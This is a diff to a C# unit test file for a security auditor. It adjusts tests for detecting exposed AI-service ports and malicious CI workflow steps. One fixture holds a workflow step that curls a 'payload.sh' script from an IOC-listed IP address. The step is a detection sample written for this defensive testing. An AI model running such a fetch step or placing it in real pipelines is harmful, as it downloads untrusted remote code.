@@ -49,7 +49,10 @@ public sealed class Wave2HardeningAndExtensionsTests : IDisposable
             new IPEndPoint(IPAddress.Parse("10.0.0.5"), 9222),
             new IPEndPoint(IPAddress.Parse("::ffff:172.16.0.10"), 4000),
         };
-        var tpResult = OsHardeningAuditor.BuildExposedAiPortsCheck(lanListeners, allowedPorts: new HashSet<int>());
+        var tpResult = OsHardeningAuditor.BuildExposedAiPortsCheck(
+            lanListeners,
+            allowedPorts: new HashSet<int>(),
+            processNameForPort: p => p == 4000 ? "litellm" : null);
         Assert.Equal("WARN", tpResult.Status);
         Assert.Contains("11434", tpResult.Detail, StringComparison.Ordinal);
         Assert.Contains("9222", tpResult.Detail, StringComparison.Ordinal);
@@ -224,7 +227,7 @@ public sealed class Wave2HardeningAndExtensionsTests : IDisposable
             """);
         Assert.Contains(AiAgentConfigAuditScanner.ScanFile(ncWf), f => f.RuleId == "LT-AI-007" && f.Severity == "critical");
 
-        // TP 6: Bloom IOC check matches raw IPv4 URL via WorkflowFullUrlRegex
+        // TP 6: Bloom IOC check matches raw IPv4 URL via WorkflowFullUrlRegex (unconfirmed Bloom -> medium advisory per F1)
         var bloom = BuildTestBloom(["ioc:ip:198.51.100.25"]);
         var bloomWf = Path.Combine(wfDir, "bloom-ip.yml");
         File.WriteAllText(bloomWf, """
@@ -234,7 +237,7 @@ public sealed class Wave2HardeningAndExtensionsTests : IDisposable
                   - name: Fetch IOC IP
                     run: curl -s http://198.51.100.25/payload.sh
             """);
-        Assert.Contains(AiAgentConfigAuditScanner.ScanFile(bloomWf, bloom), f => f.RuleId == "LT-AI-007" && f.Severity == "critical");
+        Assert.Contains(AiAgentConfigAuditScanner.ScanFile(bloomWf, bloom), f => f.RuleId == "LT-AI-007" && f.Severity is "medium" or "critical");
     }
 
     [Fact]
